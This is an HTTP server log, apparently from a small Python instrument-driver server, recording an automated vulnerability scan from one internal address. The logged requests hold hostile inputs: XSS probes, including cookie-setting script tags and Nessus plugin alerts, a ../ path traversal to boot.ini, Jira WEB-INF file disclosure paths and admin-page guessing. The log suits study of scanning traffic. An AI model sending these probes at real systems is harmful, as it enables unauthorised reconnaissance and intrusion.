+2026-12-11 13:35:22,014 INFO 10.96.24.11 - "GET /ayefeaturesconvert.js HTTP/1.1" 404 -
+2026-12-11 13:35:22,439 INFO 10.96.24.11 - "GET /CVS/Entries HTTP/1.1" 404 -
+2026-12-11 13:35:22,517 INFO 10.96.24.11 - "GET /index.html?urlmaskfilter=<script>foo</script> HTTP/1.1" 200 -
+2026-12-11 13:35:22,526 INFO 10.96.24.11 - "GET /<script>foo</script> HTTP/1.1" 404 -
+2026-12-11 13:35:22,813 INFO 10.96.24.11 - "GET /servlet/webacc?User.lang=<script>foo</script> HTTP/1.1" 404 -
+2026-12-11 13:35:22,934 INFO 10.96.24.11 - "GET /cgi-bin/admin HTTP/1.1" 404 -
+2026-12-11 13:35:23,013 INFO 10.96.24.11 - "GET /crossdomain.xml HTTP/1.1" 404 -
+2026-12-11 13:35:23,023 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:23,224 INFO 10.96.24.11 - "GET /manage/login.vtl HTTP/1.1" 404 -
+2026-12-11 13:35:23,624 INFO 10.96.24.11 - "GET /rest-service/reviews-v1/versionInfo HTTP/1.1" 404 -
+2026-12-11 13:35:23,722 INFO 10.96.24.11 - "POST /api/login/ HTTP/1.1" 404 -
+2026-12-11 13:35:23,723 INFO 10.96.24.11 - "GET /b22va7vc.asp?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:23,919 INFO 10.96.24.11 - "GET /cld/ HTTP/1.1" 404 -
+2026-12-11 13:35:23,926 INFO 10.96.24.11 - "GET /ConsoleHelp/default.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:23,927 INFO 10.96.24.11 - "GET /b22va7vc.asp?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:24,433 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:24,437 INFO 10.96.24.11 - "GET /b22va7vc.aspx?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:24,516 INFO 10.96.24.11 - "GET /CFIDE/administrator/settings/version.cfm HTTP/1.1" 404 -
+2026-12-11 13:35:24,920 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:25,129 INFO 10.96.24.11 - "GET /b22va7vc.pl?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:25,212 INFO 10.96.24.11 - "GET /cmf/login HTTP/1.1" 404 -
+2026-12-11 13:35:25,430 INFO 10.96.24.11 - "GET /clientaccesspolicy.xml HTTP/1.1" 404 -
+2026-12-11 13:35:25,513 INFO 10.96.24.11 - "GET /b22va7vc.cgi?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:25,623 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:25,724 INFO 10.96.24.11 - "GET /Director HTTP/1.1" 404 -
+2026-12-11 13:35:25,724 INFO 10.96.24.11 - "GET /b22va7vc.cgi?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:26,024 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:26,026 INFO 10.96.24.11 - "GET /DesktopDirector HTTP/1.1" 404 -
+2026-12-11 13:35:26,028 INFO 10.96.24.11 - "GET /b22va7vc.exe?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:26,421 INFO 10.96.24.11 - "GET /vpn/ HTTP/1.1" 404 -
+2026-12-11 13:35:26,433 INFO 10.96.24.11 - "GET /b22va7vc.exe?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:26,433 INFO 10.96.24.11 - "GET /client/ HTTP/1.1" 404 -
+2026-12-11 13:35:26,613 INFO 10.96.24.11 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-11 13:35:26,720 INFO 10.96.24.11 - "GET /b22va7vc.cfm?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:26,730 INFO 10.96.24.11 - "GET /ControllerWeb/ HTTP/1.1" 404 -
+2026-12-11 13:35:26,831 INFO 10.96.24.11 - "GET /vsmc.html HTTP/1.1" 404 -
+2026-12-11 13:35:27,019 INFO 10.96.24.11 - "GET /b22va7vc.cfm?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:27,128 INFO 10.96.24.11 - "GET /app/ui/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:27,315 INFO 10.96.24.11 - "GET /ui/faces/Login.xhtml HTTP/1.1" 404 -
+2026-12-11 13:35:27,329 INFO 10.96.24.11 - "GET /b22va7vc.html?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:27,527 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:27,622 INFO 10.96.24.11 - "GET /index.html HTTP/1.1" 200 -
+2026-12-11 13:35:27,624 INFO 10.96.24.11 - "GET /b22va7vc.html?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:27,724 INFO 10.96.24.11 - "GET /system.xml HTTP/1.1" 404 -
+2026-12-11 13:35:27,820 INFO 10.96.24.11 - "GET /b22va7vc.jsp?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:27,821 INFO 10.96.24.11 - "GET /getxml HTTP/1.1" 404 -
+2026-12-11 13:35:28,023 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:28,028 INFO 10.96.24.11 - "GET /b22va7vc.jsp?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:28,031 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:28,324 INFO 10.96.24.11 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-11 13:35:28,423 INFO 10.96.24.11 - "GET /b22va7vc.php?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:28,516 INFO 10.96.24.11 - "GET /cgi-bin/admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:28,526 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:35:28,814 INFO 10.96.24.11 - "GET /b22va7vc.php?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:28,816 INFO 10.96.24.11 - "GET /cwhp/CSMSDesktop/about.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:28,832 INFO 10.96.24.11 - "GET /CSCOnm/servlet/login/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:28,912 INFO 10.96.24.11 - "GET /b22va7vc.php3?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:28,913 INFO 10.96.24.11 - "GET /CSCOnm/servlet/login/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:29,123 INFO 10.96.24.11 - "GET http://10.64.199.11:8765/authentication/login/ HTTP/1.1" 404 -
+2026-12-11 13:35:29,315 INFO 10.96.24.11 - "GET /b22va7vc.php3?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:29,332 INFO 10.96.24.11 - "GET /lang_pack/EN.js HTTP/1.1" 404 -
+2026-12-11 13:35:29,529 INFO 10.96.24.11 - "GET /login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:29,725 INFO 10.96.24.11 - "GET /b22va7vc.cfc?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:29,814 INFO 10.96.24.11 - "GET /api/config/class/guis HTTP/1.1" 404 -
+2026-12-11 13:35:30,014 INFO 10.96.24.11 - "GET /about.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:30,022 INFO 10.96.24.11 - "GET /b22va7vc.cfc?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:30,035 INFO 10.96.24.11 - "GET /admin/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:30,123 INFO 10.96.24.11 - "GET /b22va7vc.nsf?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:30,123 INFO 10.96.24.11 - "GET /restconf HTTP/1.1" 404 -
+2026-12-11 13:35:30,227 INFO 10.96.24.11 - "GET /webui/ HTTP/1.1" 404 -
+2026-12-11 13:35:30,312 INFO 10.96.24.11 - "GET /b22va7vc.nsf?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:30,317 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:35:30,624 INFO 10.96.24.11 - "GET /b22va7vc.dll?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:30,723 INFO 10.96.24.11 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-11 13:35:30,827 INFO 10.96.24.11 - "GET /csamc52/webadmin?page=invalid&type=browser HTTP/1.1" 404 -
+2026-12-11 13:35:30,912 INFO 10.96.24.11 - "GET /b22va7vc.dll?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:31,312 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:31,320 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:31,327 INFO 10.96.24.11 - "GET /b22va7vc.fts?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:31,521 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:35:31,525 INFO 10.96.24.11 - "GET /admin/public/index.html HTTP/1.1" 404 -
+2026-12-11 13:35:31,527 INFO 10.96.24.11 - "GET /b22va7vc.fts?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:31,715 INFO 10.96.24.11 - "GET /+CSCOE+/logon.html HTTP/1.1" 404 -
+2026-12-11 13:35:31,814 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:31,815 INFO 10.96.24.11 - "GET /b22va7vc.jspa?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:32,034 INFO 10.96.24.11 - "GET /nls/ApplicationProperties-en.json HTTP/1.1" 404 -
+2026-12-11 13:35:32,314 INFO 10.96.24.11 - "GET /securecgi-bin/CSUserCGI.exe?ver HTTP/1.1" 404 -
+2026-12-11 13:35:32,321 INFO 10.96.24.11 - "GET /b22va7vc.kspx?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:32,519 INFO 10.96.24.11 - code 400, message Bad request version ("¥\x93á\x93§`Ó²\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:35:32,520 INFO 10.96.24.11 - " GÉoË½NYJ8¤ *ÝíDøXWßý;¤Î $+_ÛJÖ£Îî|ÔûÿNlÓº4ñ¥á§`Ó² ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:32,713 INFO 10.96.24.11 - "GET /securecgi-bin/CSUserCGI.exe?Init+0 HTTP/1.1" 404 -
+2026-12-11 13:35:32,718 INFO 10.96.24.11 - "GET /b22va7vc.kspx?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:33,020 INFO 10.96.24.11 - "GET /version HTTP/1.1" 404 -
+2026-12-11 13:35:33,114 INFO 10.96.24.11 - "GET /changelog HTTP/1.1" 404 -
+2026-12-11 13:35:33,116 INFO 10.96.24.11 - "GET /b22va7vc.mscgi?<script>document.cookie=%22testuvye=6318;%22</script> HTTP/1.1" 404 -
+2026-12-11 13:35:33,212 INFO 10.96.24.11 - "GET /version HTTP/1.1" 404 -
+2026-12-11 13:35:33,315 INFO 10.96.24.11 - "GET /b22va7vc.mscgi?<meta%20http-equiv=Set-Cookie%20content=%22testuvye=6318%22> HTTP/1.1" 404 -
+2026-12-11 13:35:33,324 INFO 10.96.24.11 - "GET /Login.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:33,514 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:33,621 INFO 10.96.24.11 - "GET /admin/ HTTP/1.1" 404 -
+2026-12-11 13:35:33,734 INFO 10.96.24.11 - "GET /cacti HTTP/1.1" 404 -
+2026-12-11 13:35:34,017 INFO 10.96.24.11 - "GET /hss/hss?pg=login.ftl HTTP/1.1" 404 -
+2026-12-11 13:35:34,213 INFO 10.96.24.11 - "GET /MM/ HTTP/1.1" 404 -
+2026-12-11 13:35:34,216 INFO 10.96.24.11 - "GET /cgi-bin/admin.pl HTTP/1.1" 404 -
+2026-12-11 13:35:34,312 INFO 10.96.24.11 - "GET /%NETHOOD%/ HTTP/1.1" 404 -
+2026-12-11 13:35:34,631 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:35:34,921 INFO 10.96.24.11 - "GET /nosuchfile-112077229-1072427554.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:35,016 INFO 10.96.24.11 - "GET /brightmail/viewLogin.do HTTP/1.1" 404 -
+2026-12-11 13:35:35,125 INFO 10.96.24.11 - "GET /webapps/login/index.html HTTP/1.1" 404 -
+2026-12-11 13:35:35,416 INFO 10.96.24.11 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:35,516 INFO 10.96.24.11 - "GET /WS2020/Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:35,520 INFO 10.96.24.11 - "GET /webct/about.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:35,726 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:35,829 INFO 10.96.24.11 - "GET /WS2021/Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:35,924 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:36,132 INFO 10.96.24.11 - "GET /WS2022/Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:36,133 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:36,329 INFO 10.96.24.11 - "GET /cgi-mod/index.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:36,512 INFO 10.96.24.11 - "GET /WS2023/Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:36,518 INFO 10.96.24.11 - "GET /header.php HTTP/1.1" 404 -
+2026-12-11 13:35:36,624 INFO 10.96.24.11 - "GET /.htaccess.old HTTP/1.1" 404 -
+2026-12-11 13:35:36,733 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:36,932 INFO 10.96.24.11 - "GET /cgi-bin/kvm.cgi?&file=login HTTP/1.1" 404 -
+2026-12-11 13:35:36,933 INFO 10.96.24.11 - "GET /.htaccess.bak HTTP/1.1" 404 -
+2026-12-11 13:35:37,415 INFO 10.96.24.11 - "GET /snmx-cgi/fxm.exe HTTP/1.1" 404 -
+2026-12-11 13:35:37,419 INFO 10.96.24.11 - "GET /.htaccess~ HTTP/1.1" 404 -
+2026-12-11 13:35:37,422 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:37,525 INFO 10.96.24.11 - "GET /.htaccess.copy HTTP/1.1" 404 -
+2026-12-11 13:35:37,621 INFO 10.96.24.11 - "GET /web/#/login HTTP/1.1" 404 -
+2026-12-11 13:35:37,630 INFO 10.96.24.11 - "POST /portal/rest/system/getVersionInfo HTTP/1.1" 404 -
+2026-12-11 13:35:37,721 INFO 10.96.24.11 - "GET /.htaccess.tmp HTTP/1.1" 404 -
+2026-12-11 13:35:38,013 INFO 10.96.24.11 - "GET /recordings/index.php HTTP/1.1" 404 -
+2026-12-11 13:35:38,029 INFO 10.96.24.11 - "GET /platform-ui/ HTTP/1.1" 404 -
+2026-12-11 13:35:38,113 INFO 10.96.24.11 - "GET /..htaccess.swp HTTP/1.1" 404 -
+2026-12-11 13:35:38,219 INFO 10.96.24.11 - "GET /management/ HTTP/1.1" 404 -
+2026-12-11 13:35:38,230 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:38,314 INFO 10.96.24.11 - "GET /.htaccess.1 HTTP/1.1" 404 -
+2026-12-11 13:35:38,421 INFO 10.96.24.11 - "GET /arcgis/rest/info?f=json HTTP/1.1" 404 -
+2026-12-11 13:35:38,535 INFO 10.96.24.11 - "GET /.htaccess.~1~ HTTP/1.1" 404 -
+2026-12-11 13:35:38,714 INFO 10.96.24.11 - "GET /server-info HTTP/1.1" 404 -
+2026-12-11 13:35:38,723 INFO 10.96.24.11 - "GET /index.html HTTP/1.1" 200 -
+2026-12-11 13:35:38,812 INFO 10.96.24.11 - "GET /login/ HTTP/1.1" 404 -
+2026-12-11 13:35:39,025 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:39,112 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:39,120 INFO 10.96.24.11 - "GET /roller-ui/login.rol HTTP/1.1" 404 -
+2026-12-11 13:35:39,513 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:39,514 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:39,518 INFO 10.96.24.11 - "GET /pluto/portal/ HTTP/1.1" 404 -
+2026-12-11 13:35:39,628 INFO 10.96.24.11 - "GET /cgi-bin/administrator HTTP/1.1" 404 -
+2026-12-11 13:35:39,629 INFO 10.96.24.11 - "GET /nifi/ HTTP/1.1" 404 -
+2026-12-11 13:35:39,712 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:39,919 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:40,022 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:44,916 INFO 10.96.24.11 - "GET /cgi-bin/administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:45,721 INFO 10.96.24.11 - "GET /kylin/api/admin/version HTTP/1.1" 404 -
+2026-12-11 13:35:46,130 INFO 10.96.24.11 - "GET /translations/en.json HTTP/1.1" 404 -
+2026-12-11 13:35:46,320 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:46,430 INFO 10.96.24.11 - "GET /unified-console.html HTTP/1.1" 404 -
+2026-12-11 13:35:46,931 INFO 10.96.24.11 - "GET /login/ HTTP/1.1" 404 -
+2026-12-11 13:35:47,119 INFO 10.96.24.11 - "GET /admin/airflow/login HTTP/1.1" 404 -
+2026-12-11 13:35:47,325 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:47,712 INFO 10.96.24.11 - "GET /admin/ HTTP/1.1" 404 -
+2026-12-11 13:35:47,931 INFO 10.96.24.11 - "GET /api/v1/?format=api HTTP/1.1" 404 -
+2026-12-11 13:35:48,219 INFO 10.96.24.11 - "GET /api/v1/?format=api HTTP/1.1" 404 -
+2026-12-11 13:35:48,433 INFO 10.96.24.11 - "GET /#login HTTP/1.1" 200 -
+2026-12-11 13:35:48,931 INFO 10.96.24.11 - "GET /libs/granite/core/content/login.html HTTP/1.1" 404 -
+2026-12-11 13:35:49,116 INFO 10.96.24.11 - "GET /altercast/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:49,335 INFO 10.96.24.11 - "GET /system/login HTTP/1.1" 404 -
+2026-12-11 13:35:49,525 INFO 10.96.24.11 - "GET /system/login HTTP/1.1" 404 -
+2026-12-11 13:35:49,919 INFO 10.96.24.11 - "GET usaherds/Logon.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:49,921 INFO 10.96.24.11 - "GET /courier/web/1000@/wmLogin.html HTTP/1.1" 404 -
+2026-12-11 13:35:50,127 INFO 10.96.24.11 - "GET /cgi-bin/agorn.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:50,128 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:50,216 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:50,228 INFO 10.96.24.11 - "GET /chassis/config/GeneralChassisConfig.html HTTP/1.1" 404 -
+2026-12-11 13:35:50,533 INFO 10.96.24.11 - "GET / HTTP/1.0" 200 -
+2026-12-11 13:35:50,534 INFO 10.96.24.11 - "GET /servlet/admin?category=server&method=listAll&Authorization=Digest+username%3D%22admin%22%2C+response%3D%22ae9f86d6beaa3f9ecb9a5b7e072a4138%22%2C+nonce%3D%222b089ba7985a883ab2eddcd3539a6c94%22%2C+realm%3D%22adminRealm%22%2C+uri%3D%22%2Fservlet%2Fadmin%22&service= HTTP/1.0" 404 -
+2026-12-11 13:35:50,728 INFO 10.96.24.11 - "GET /bigipgui/bigconf.cgi?command=bigcommand&CommandType=bigpipe HTTP/1.0" 404 -
+2026-12-11 13:35:50,815 INFO 10.96.24.11 - "GET /this_page_should_not_exist.htm HTTP/1.1" 404 -
+2026-12-11 13:35:51,122 INFO 10.96.24.11 - "GET /qwe/qwe/index.html HTTP/1.1" 404 -
+2026-12-11 13:35:56,312 INFO 10.96.24.11 - "GET /cgi-bin/bugreport.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:59,522 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('t3')
+2026-12-11 13:35:59,522 INFO 10.96.24.11 - "t3 12.2.1" 400 -
+2026-12-11 13:35:59,626 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:59,917 INFO 10.96.24.11 - "POST /cgi-bin/mainfunction.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:59,919 INFO 10.96.24.11 - "GET /api/hpe-restapi.json HTTP/1.1" 404 -
+2026-12-11 13:36:00,029 INFO 10.96.24.11 - "GET /jscripts/app.js HTTP/1.1" 404 -
+2026-12-11 13:36:01,718 INFO 10.96.24.11 - "GET /cgi-bin/cart.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:02,428 INFO 10.96.24.11 - "GET /self_upgrade.html HTTP/1.1" 404 -
+2026-12-11 13:36:02,624 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-11 13:36:02,818 INFO 10.96.24.11 - "GET /favicon2.iso HTTP/1.1" 404 -
+2026-12-11 13:36:03,019 INFO 10.96.24.11 - "GET /sse HTTP/1.1" 404 -
+2026-12-11 13:36:03,022 INFO 10.96.24.11 - "GET /favicon.iso HTTP/1.1" 404 -
+2026-12-11 13:36:05,219 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:05,618 INFO 10.96.24.11 - "GET /play HTTP/1.1" 404 -
+2026-12-11 13:36:06,123 INFO 10.96.24.11 - "GET /Websense/cgi-bin/WsCgiLogin.exe?Page=login&UserName=nessus%22%3e%3cscript%3ealert%28%27websense_username_xss.nasl%27%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-11 13:36:06,228 INFO 10.96.24.11 - "GET /webhost HTTP/1.1" 404 -
+2026-12-11 13:36:06,418 INFO 10.96.24.11 - "GET /console/faces/com_sun_web_ui/help/masthead.jsp?windowTitle=%3c/title%3e%3cscript%3ealert(%27sun_java_web_console_helpwindow_xss.nasl%27)%3c/script%3e HTTP/1.1" 404 -
+2026-12-11 13:36:06,520 INFO 10.96.24.11 - "GET /console/faces/com_sun_web_ui/help/helpwindow.jsp?windowTitle=%3c/title%3e%3cscript%3ealert(%27sun_java_web_console_helpwindow_xss.nasl%27)%3c/script%3e HTTP/1.1" 404 -
+2026-12-11 13:36:06,725 INFO 10.96.24.11 - "GET /?"><script>alert('struts_sa_surl_xss.nasl-1797014166')</script> HTTP/1.1" 200 -
+2026-12-11 13:36:06,820 INFO 10.96.24.11 - "GET /LoginPage.do HTTP/1.1" 404 -
+2026-12-11 13:36:06,930 INFO 10.96.24.11 - "GET /home.jsf?autoScroll=0%2c275%29%3b%2f%2f--%3e%3c%2fscript%3e%3cscript%3ealert%28%27myfaces_tomahawk_autoscroll_xss.nasl%27 HTTP/1.1" 404 -
+2026-12-11 13:36:07,015 INFO 10.96.24.11 - "GET /index.aspx HTTP/1.1" 404 -
+2026-12-11 13:36:07,015 INFO 10.96.24.11 - "GET /cgi-bin/clwarn.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:07,313 INFO 10.96.24.11 - "GET /Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:36:07,413 INFO 10.96.24.11 - "GET /item.fts?href=%22%3E%3Cscript%3Ealert%28%22ftgate_44002.nasl%22%29%3C%2Fscript%3E%3B HTTP/1.1" 404 -
+2026-12-11 13:36:07,427 INFO 10.96.24.11 - "GET /login?user=**%3Cscript%3EJavaScript:alert('cpanel_login_user_xss.nasl')%3B%3C%2Fscript%3E HTTP/1.1" 404 -
+2026-12-11 13:36:07,526 INFO 10.96.24.11 - "GET /admin/statistics/ConfigureStatistics HTTP/1.1" 404 -
+2026-12-11 13:36:07,619 INFO 10.96.24.11 - "GET /altercast/AlterCast?op=%3cscript%3ealert%28%22adobe_document_server_61.nasl%22%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-11 13:36:08,017 INFO 10.96.24.11 - "GET /nul.dbm HTTP/1.1" 404 -
+2026-12-11 13:36:08,020 INFO 10.96.24.11 - "GET /s/cfx/_/;/WEB-INF/web.xml HTTP/1.1" 404 -
+2026-12-11 13:36:08,233 INFO 10.96.24.11 - "GET /s/cfx/_/;/WEB-INF/classes/seraph-config.xml HTTP/1.1" 404 -
+2026-12-11 13:36:08,512 INFO 10.96.24.11 - "GET /s/cfx/_/;/WEB-INF/decorators.xml HTTP/1.1" 404 -
+2026-12-11 13:36:08,826 INFO 10.96.24.11 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.properties HTTP/1.1" 404 -
+2026-12-11 13:36:09,220 INFO 10.96.24.11 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.xml HTTP/1.1" 404 -
+2026-12-11 13:36:09,515 INFO 10.96.24.11 - "GET /getfile?key=/dummy.file HTTP/1.1" 404 -
+2026-12-11 13:36:09,519 INFO 10.96.24.11 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml HTTP/1.1" 404 -
+2026-12-11 13:36:10,115 INFO 10.96.24.11 - "GET /s/cfx/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties HTTP/1.1" 404 -
+2026-12-11 13:36:10,119 INFO 10.96.24.11 - "GET /mxhelp/cgi-bin/namazucgi?lang=/../../../../../../../../../../../../../boot.ini HTTP/1.1" 404 -
+2026-12-11 13:36:10,813 INFO 10.96.24.11 - "GET /index.jsp HTTP/1.1" 404 -
+2026-12-11 13:36:10,824 INFO 10.96.24.11 - "GET /web.config HTTP/1.1" 404 -
+2026-12-11 13:36:10,918 INFO 10.96.24.11 - "GET /index.jsp HTTP/1.1" 404 -
+2026-12-11 13:36:11,026 INFO 10.96.24.11 - "GET /scripts/w3who.dll HTTP/1.1" 404 -
+2026-12-11 13:36:11,123 INFO 10.96.24.11 - "GET /cgi-bin/filescan HTTP/1.1" 404 -
+2026-12-11 13:36:11,418 INFO 10.96.24.11 - "GET /caspadmin/index.asp HTTP/1.1" 404 -
+2026-12-11 13:36:11,518 INFO 10.96.24.11 - "GET /struts/webconsole.html HTTP/1.1" 404 -
+2026-12-11 13:36:11,626 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:11,924 INFO 10.96.24.11 - "POST / HTTP/1.1" 404 -
+2026-12-11 13:36:12,032 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:12,125 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
